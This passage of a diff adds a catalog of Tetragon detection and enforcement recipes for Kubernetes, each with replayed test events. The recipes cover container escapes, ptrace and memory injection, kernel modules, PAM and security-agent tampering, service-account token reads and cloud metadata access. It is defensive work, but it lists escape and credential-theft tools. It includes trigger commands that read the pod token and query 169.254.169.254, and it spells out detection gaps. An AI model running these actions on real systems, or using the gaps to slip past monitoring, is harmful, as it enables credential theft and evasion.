+     "readback": "Report, without blocking, when any process executes a binary whose path is /usr/bin/nsenter, /usr/bin/unshare, /usr/sbin/chroot, /usr/bin/chroot, /sbin/capsh, /usr/sbin/capsh, /bin/mount or /usr/bin/mount, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/nsenter",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "nsenter -t 1 -a from a privileged pod"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/sbin/chroot",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "chroot into the mounted node disk"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/lsns",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "listing namespaces changes nothing"
+      },
+      {
+       "event": "exec",
+       "process": "/bin/busybox",
+       "target": "/bin/busybox",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "busybox nsenter on Alpine"
+      },
+      {
+       "event": "syscall",
+       "process": "/tmp/escape",
+       "target": "sys_setns",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the system call made directly"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "escape-tool-exec.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process executes a binary whose path is /usr/bin/nsenter, /usr/bin/unshare, /usr/sbin/chroot, /usr/bin/chroot, /sbin/capsh, /usr/sbin/capsh, /bin/mount or /usr/bin/mount, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/nsenter",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "nsenter -t 1 -a from a privileged pod"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/sbin/chroot",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "chroot into the mounted node disk"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/lsns",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "listing namespaces changes nothing"
+      },
+      {
+       "event": "exec",
+       "process": "/bin/busybox",
+       "target": "/bin/busybox",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "busybox nsenter on Alpine"
+      },
+      {
+       "event": "syscall",
+       "process": "/tmp/escape",
+       "target": "sys_setns",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the system call made directly"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/nsenter",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "ptrace-injection",
+   "title": "Process attached to with ptrace",
+   "tactic": "Privilege Escalation",
+   "techniques": [
+    "T1055.008"
+   ],
+   "why": "ptrace lets one process control another: read its memory, change its code, act with its identity. Outside debugging it is rare in production.",
+   "misses": [
+    "process_vm_writev and writes to /proc/<pid>/mem, which change memory without ptrace. The process memory recipe covers the second.",
+    "A debugger from the excluded list in the attacker's hands."
+   ],
+   "false_positives": [
+    "Crash reporters, profilers and JVM tools that attach to a process.",
+    "Sandboxes that are built on ptrace."
+   ],
+   "tune": "If no one debugs in production, remove gdb, strace and dlv from the excluded list one by one until only a path that does not exist is left.",
+   "trigger": "kubectl exec -n prod deploy/web -- python3 -c 'import ctypes; ctypes.CDLL(None).ptrace(0, 0, 0, 0)'   # asks to be traced, harmless; needs Python in the image",
+   "hook": "sys_ptrace",
+   "enforce_note": "ptrace fails with EPERM for everything except the listed debuggers.",
+   "variants": {
+    "audit": {
+     "file": "ptrace-injection.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running any binary other than /usr/bin/gdb, /usr/bin/strace, /go/bin/dlv and /usr/local/bin/dlv calls ptrace, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "syscall",
+       "process": "/usr/bin/python3.12",
+       "target": "sys_ptrace",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "injecting code into another process"
+      },
+      {
+       "event": "syscall",
+       "process": "/tmp/.x",
+       "target": "sys_ptrace",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a purpose-built injector"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/gdb",
+       "target": "sys_ptrace",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a debugger on the excluded list"
+      },
+      {
+       "event": "syscall",
+       "process": "/tmp/.x",
+       "target": "sys_process_vm_writev",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same injection without ptrace"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "ptrace-injection.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when a process running any binary other than /usr/bin/gdb, /usr/bin/strace, /go/bin/dlv and /usr/local/bin/dlv calls ptrace, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "syscall",
+       "process": "/usr/bin/python3.12",
+       "target": "sys_ptrace",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "injecting code into another process"
+      },
+      {
+       "event": "syscall",
+       "process": "/tmp/.x",
+       "target": "sys_ptrace",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a purpose-built injector"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/gdb",
+       "target": "sys_ptrace",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a debugger on the excluded list"
+      },
+      {
+       "event": "syscall",
+       "process": "/tmp/.x",
+       "target": "sys_process_vm_writev",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same injection without ptrace"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/python3.12",
+       "target": "sys_ptrace",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "process-memory-write",
+   "title": "Another process's memory changed through /proc",
+   "tactic": "Privilege Escalation",
+   "techniques": [
+    "T1055.009"
+   ],
+   "why": "Writing to /proc/<pid>/mem changes a running program without ptrace and without touching its file on disk. The same match covers /dev/mem.",
+   "misses": [
+    "process_vm_writev, which needs no file."
+   ],
+   "false_positives": [
+    "Debuggers that are not on the excluded list.",
+    "Any file named mem."
+   ],
+   "tune": "Deploy it together with the ptrace recipe. Each covers part of the other's blind spot.",
+   "trigger": "kubectl exec -n prod deploy/web -- sh -c 'echo test > /tmp/mem; rm /tmp/mem'",
+   "hook": "security_file_permission",
+   "enforce_note": "Nothing in an application namespace should do this.",
+   "variants": {
+    "audit": {
+     "file": "process-memory-write.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running any binary other than /usr/bin/gdb, /usr/bin/strace, /go/bin/dlv and /usr/local/bin/dlv writes to a file whose path ends with /mem, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/python3.12",
+       "target": "/proc/1/mem",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "patching the main process"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/dd",
+       "target": "/dev/mem",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "physical memory, where the kernel still allows it"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/gdb",
+       "target": "/proc/2210/mem",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a debugger setting a breakpoint"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/local/bin/app",
+       "target": "/var/lib/app/mem.db",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a file whose name only starts with mem"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/python3.12",
+       "target": "sys_process_vm_writev",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same change by system call"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "process-memory-write.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when a process running any binary other than /usr/bin/gdb, /usr/bin/strace, /go/bin/dlv and /usr/local/bin/dlv writes to a file whose path ends with /mem, in every pod in namespace prod. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/python3.12",
+       "target": "/proc/1/mem",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "patching the main process"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/dd",
+       "target": "/dev/mem",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "physical memory, where the kernel still allows it"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/gdb",
+       "target": "/proc/2210/mem",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a debugger setting a breakpoint"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/local/bin/app",
+       "target": "/var/lib/app/mem.db",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a file whose name only starts with mem"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/python3.12",
+       "target": "sys_process_vm_writev",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same change by system call"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/python3.12",
+       "target": "/proc/1/mem",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "interpreter-setuid",
+   "title": "Script interpreter changes its user ID",
+   "tactic": "Privilege Escalation",
+   "techniques": [
+    "T1548.001"
+   ],
+   "why": "An interpreter that was left with a setuid bit or the CAP_SETUID capability becomes root in one line. Interpreters seldom change their user ID otherwise.",
+   "misses": [
+    "setresuid and setreuid, which do the same with other system calls.",
+    "Compiled setuid programs.",
+    "The policy does not look at the target ID, so dropping to a normal user looks like becoming root."
+   ],
+   "false_positives": [
+    "Python application servers, such as gunicorn, that start as root and drop to a service user."
+   ],
+   "tune": "Run servers as a non-root user from the start (runAsNonRoot: true) and that noise goes away.",
+   "trigger": "kubectl exec -n prod deploy/web -- python3 -c 'import os; os.setuid(os.getuid())'   # changes nothing, still seen; needs Python in the image",
+   "hook": "sys_setuid",
+   "no_enforce_reason": "It cannot tell gaining root from giving it up. Blocking would keep servers from dropping their privileges.",
+   "variants": {
+    "audit": {
+     "file": "interpreter-setuid.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running /usr/bin/python3.11, /usr/bin/python3.12, /usr/bin/python3.13, /usr/local/bin/python3.11, /usr/local/bin/python3.12, /usr/local/bin/python3.13, /usr/bin/perl, /bin/bash, /usr/bin/bash, /bin/dash or /usr/bin/dash calls setuid, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "syscall",
+       "process": "/usr/bin/python3.12",
+       "target": "sys_setuid",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "python with CAP_SETUID becoming root"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/perl",
+       "target": "sys_setuid",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "the same in Perl"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/sudo",
+       "target": "sys_setuid",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "sudo doing its job"
+      },
+      {
+       "event": "syscall",
+       "process": "/usr/bin/python3.12",
+       "target": "sys_setresuid",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a sibling system call"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "kernel-module-tool-exec",
+   "title": "Kernel module tool started",
+   "tactic": "Privilege Escalation",
+   "techniques": [
+    "T1547.006",
+    "T1611"
+   ],
+   "why": "A kernel module runs with full control of the node, below everything that watches it. insmod and modprobe are usually symlinks to kmod, so kmod is on the list.",
+   "misses": [
+    "A program that loads the module itself through finit_module.",
+    "busybox insmod, whose path is /bin/busybox."
+   ],
+   "false_positives": [
+    "GPU, storage and network DaemonSets that load drivers.",
+    "kube-proxy in IPVS mode.",
+    "Nodes while they boot.",
+    "lsmod and modinfo, which only read. Where they are links to kmod, the resolved program is kmod too."
+   ],
+   "tune": "List which DaemonSets load modules. Anything else is a finding.",
+   "trigger": "kubectl exec -n prod deploy/web -- modprobe --version   # needs kmod in the image",
+   "hook": "security_bprm_check",
+   "enforce_note": "Denies the tools in application namespaces. Drivers belong to infrastructure namespaces.",
+   "variants": {
+    "audit": {
+     "file": "kernel-module-tool-exec.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process executes a binary whose path is /bin/kmod, /usr/bin/kmod, /sbin/insmod, /usr/sbin/insmod, /sbin/modprobe or /usr/sbin/modprobe, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/kmod",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "insmod, after the symlink is resolved"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/sbin/insmod",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a distribution that ships insmod as its own file"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/sbin/sysctl",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "another administration tool"
+      },
+      {
+       "event": "syscall",
+       "process": "/tmp/.x",
+       "target": "sys_finit_module",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a program loading the module itself"
+      },
+      {
+       "event": "exec",
+       "process": "/bin/busybox",
+       "target": "/bin/busybox",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "busybox insmod on Alpine"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "kernel-module-tool-exec.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process executes a binary whose path is /bin/kmod, /usr/bin/kmod, /sbin/insmod, /usr/sbin/insmod, /sbin/modprobe or /usr/sbin/modprobe, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/kmod",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "insmod, after the symlink is resolved"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/sbin/insmod",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a distribution that ships insmod as its own file"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/sbin/sysctl",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "another administration tool"
+      },
+      {
+       "event": "syscall",
+       "process": "/tmp/.x",
+       "target": "sys_finit_module",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a program loading the module itself"
+      },
+      {
+       "event": "exec",
+       "process": "/bin/busybox",
+       "target": "/bin/busybox",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "busybox insmod on Alpine"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/kmod",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "pam-config-write",
+   "title": "PAM login modules changed",
+   "tactic": "Defense Impairment",
+   "techniques": [
+    "T1556.003"
+   ],
+   "why": "PAM decides whether a password is right. A changed module can accept a master password, or save every password typed.",
+   "misses": [
+    "A module moved into place, because a rename is not a write.",
+    "ARM nodes on Debian or Ubuntu, where the directory is /usr/lib/aarch64-linux-gnu/security. Swap it in."
+   ],
+   "false_positives": [
+    "Package upgrades on nodes.",
+    "authselect, pam-auth-update and configuration management."
+   ],
+   "tune": "Compare hits with your patch window: a change outside it is the interesting one.",
+   "trigger": "echo '# test' | sudo tee /etc/pam.d/zz-test > /dev/null; sudo rm /etc/pam.d/zz-test   # on a node",
+   "hook": "security_file_permission",
+   "no_enforce_reason": "It matters on nodes, where a denied write during a package upgrade can leave login broken.",
+   "variants": {
+    "audit": {
+     "file": "pam-config-write.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process writes to a file whose path starts with /etc/pam.d/, /lib/x86_64-linux-gnu/security/, /usr/lib/x86_64-linux-gnu/security/, /lib64/security/, /usr/lib64/security/ or /usr/lib/security/, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/cp",
+       "target": "/usr/lib/x86_64-linux-gnu/security/pam_unix.so",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "replacing the password module"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/etc/pam.d/sshd",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "adding a module to SSH logins"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/sbin/sshd",
+       "target": "/etc/pam.d/sshd",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a normal login"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/cp",
+       "target": "/usr/lib/aarch64-linux-gnu/security/pam_unix.so",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same on an ARM node"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "security-agent-config-write",
+   "title": "Security agent or audit configuration changed",
+   "tactic": "Defense Impairment",
+   "techniques": [
+    "T1685"
+   ],
+   "why": "Attackers try to blind the sensors before they make noise. This watches the configuration files of Tetragon itself, Falco, auditd and rsyslog on nodes.",
+   "misses": [
+    "Policies deleted through the Kubernetes API. Watch tracingpolicies in the API server's audit log.",
+    "The agent being killed or its image being replaced.",
+    "Files moved into place or deleted."
+   ],
+   "false_positives": [
+    "Configuration management and package upgrades."
+   ],
+   "tune": "Send these events off the node, so that an attacker there cannot remove them.",
+   "trigger": "echo '# test' | sudo tee /etc/audit/zz-test > /dev/null; sudo rm /etc/audit/zz-test   # on a node with auditd",
+   "hook": "security_file_permission",
+   "no_enforce_reason": "It covers the agents' own files on nodes. A block could stop an agent from being fixed or upgraded.",
+   "variants": {
+    "audit": {
+     "file": "security-agent-config-write.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process writes to a file whose path starts with /etc/tetragon/, /etc/falco/, /etc/audit/ or /etc/rsyslog, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those). Prefix compares bytes, not directories: /etc/rsyslog also matches /etc/rsyslogx. End it with / to mean a directory.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_write",
+       "process": "/usr/bin/sed",
+       "target": "/etc/audit/rules.d/sedA1",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "sed -i works in the same directory, so it is seen"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/bash",
+       "target": "/etc/falco/falco_rules.local.yaml",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "adding an exception for the attacker's tool"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/sbin/auditd",
+       "target": "/etc/audit/auditd.conf",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "auditd starting"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/kubectl",
+       "target": "10.96.0.1:443",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "kubectl delete tracingpolicy goes through the API"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "service-account-token-read",
+   "title": "Command-line tool reads the pod's service account token",
+   "tactic": "Credential Access",
+   "techniques": [
+    "T1528",
+    "T1552.001"
+   ],
+   "why": "The mounted token is a ready-made login to the Kubernetes API, so it is an early target for anyone with a shell in a pod. The token file is a symlink into a dated directory, so an exact match on .../serviceaccount/token does not fire. This recipe matches the directory.",
+   "misses": [
+    "The application's own runtime reading the token. A compromised Python or Java process looks the same as a normal API client.",
+    "The same token read on the node, under /var/lib/kubelet/pods.",
+    "A copied or renamed tool. The list names binaries by path."
+   ],
+   "false_positives": [
+    "Entrypoint scripts that cat the token to call the API with curl.",
+    "People debugging with kubectl exec."
+   ],
+   "tune": "If the workload never calls the Kubernetes API, set automountServiceAccountToken: false and the file is gone.",
+   "trigger": "kubectl exec -n prod deploy/web -- cat /var/run/secrets/kubernetes.io/serviceaccount/token > /dev/null",
+   "hook": "security_file_permission",
+   "enforce_note": "The listed tools get EPERM. Applications that read the token with their own runtime keep working.",
+   "variants": {
+    "audit": {
+     "file": "service-account-token-read.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running /bin/cat, /usr/bin/cat, /bin/head, /usr/bin/head, /bin/base64, /usr/bin/base64, /bin/cp, /usr/bin/cp, /bin/grep, /usr/bin/grep, /bin/tar, /usr/bin/tar, /bin/bash, /usr/bin/bash, /usr/bin/curl or /bin/busybox reads a file whose path starts with /run/secrets/kubernetes.io/serviceaccount/ or /var/run/secrets/kubernetes.io/serviceaccount/, on every node, including processes on the host. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/run/secrets/kubernetes.io/serviceaccount/..2026_12_15_09_30_00.123/token",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "cat on the token; the kernel reports the resolved, dated path"
+      },
+      {
+       "event": "file_read",
+       "process": "/bin/busybox",
+       "target": "/var/run/secrets/kubernetes.io/serviceaccount/..2026_12_15_09_30_00.123/token",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "the same on Alpine, where cat is busybox"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/local/bin/app",
+       "target": "/run/secrets/kubernetes.io/serviceaccount/..2026_12_15_09_30_00.123/token",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the application using its own identity"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/cp",
+       "target": "/tmp/out.txt",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the same kind of tool on another file"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/python3.12",
+       "target": "/run/secrets/kubernetes.io/serviceaccount/..2026_12_15_09_30_00.123/token",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a script in the app's own language reads it"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "service-account-token-read.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when a process running /bin/cat, /usr/bin/cat, /bin/head, /usr/bin/head, /bin/base64, /usr/bin/base64, /bin/cp, /usr/bin/cp, /bin/grep, /usr/bin/grep, /bin/tar, /usr/bin/tar, /bin/bash, /usr/bin/bash, /usr/bin/curl or /bin/busybox reads a file whose path starts with /run/secrets/kubernetes.io/serviceaccount/ or /var/run/secrets/kubernetes.io/serviceaccount/, in every pod in namespace prod. security_file_permission sees read and write calls: it does not see file access through mmap, or truncation (Tetragon's file-monitoring example adds security_mmap_file and security_path_truncate for those).",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/run/secrets/kubernetes.io/serviceaccount/..2026_12_15_09_30_00.123/token",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "cat on the token; the kernel reports the resolved, dated path"
+      },
+      {
+       "event": "file_read",
+       "process": "/bin/busybox",
+       "target": "/var/run/secrets/kubernetes.io/serviceaccount/..2026_12_15_09_30_00.123/token",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "the same on Alpine, where cat is busybox"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/local/bin/app",
+       "target": "/run/secrets/kubernetes.io/serviceaccount/..2026_12_15_09_30_00.123/token",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the application using its own identity"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/bin/cp",
+       "target": "/tmp/out.txt",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the same kind of tool on another file"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/python3.12",
+       "target": "/run/secrets/kubernetes.io/serviceaccount/..2026_12_15_09_30_00.123/token",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a script in the app's own language reads it"
+      },
+      {
+       "event": "file_read",
+       "process": "/usr/bin/cat",
+       "target": "/run/secrets/kubernetes.io/serviceaccount/..2026_12_15_09_30_00.123/token",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "cloud-metadata-access",
+   "title": "Connection to the cloud metadata service",
+   "tactic": "Credential Access",
+   "techniques": [
+    "T1552.005"
+   ],
+   "why": "On most clouds, 169.254.169.254 hands out the node's credentials to anything that can reach it. A pod that can connect may be able to act as the node. The list also has the same address as an IPv6 socket reports it, because Java and other programs that open IPv6 sockets for IPv4 addresses would otherwise slip past, and AWS's IPv6 metadata address.",
+   "misses": [
+    "Requests relayed through a proxy inside the cluster: the pod connects to the proxy, not to the address.",
+    "Container credential endpoints such as 169.254.170.2, which are a different address.",
+    "Metadata services at other addresses, such as 100.100.100.200 on Alibaba Cloud."
+   ],
+   "false_positives": [
+    "Cloud controllers, CNI plugins, node agents and monitoring daemons.",
+    "Applications whose cloud SDK uses the node role on purpose."
+   ],
+   "tune": "A NetworkPolicy that denies this address, or a required IMDSv2 with a hop limit of 1 on AWS, removes the path for ordinary pods.",
+   "trigger": "kubectl exec -n prod deploy/web -- curl -s -m 2 http://169.254.169.254/",
+   "hook": "tcp_connect",
+   "enforce_note": "Kills the process that connects. Keep it to application namespaces: node agents need this address.",
+   "variants": {
+    "audit": {
+     "file": "cloud-metadata-access.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process opens a TCP connection to 169.254.169.254, ::ffff:169.254.169.254 or fd00:ec2::254, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "169.254.169.254:80",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "curl asks for credentials"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/node",
+       "target": "169.254.169.254:80",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "server-side request forgery through the app itself"
+      },
+      {
+       "event": "connect",
+       "process": "/opt/java/openjdk/bin/java",
+       "target": "[::ffff:169.254.169.254]:80",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a Java SDK: its IPv6 socket reports the address in mapped form"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "[fd00:ec2::254]:80",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "the IPv6 metadata address on AWS"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "169.254.20.10:53",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "node-local DNS is also link-local, and is not this address"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.4.12:3128",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same request sent through an internal proxy"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "cloud-metadata-access.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Sigkill",
+     "readback": "Kill the process (SIGKILL) when any process opens a TCP connection to 169.254.169.254, ::ffff:169.254.169.254 or fd00:ec2::254, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "169.254.169.254:80",
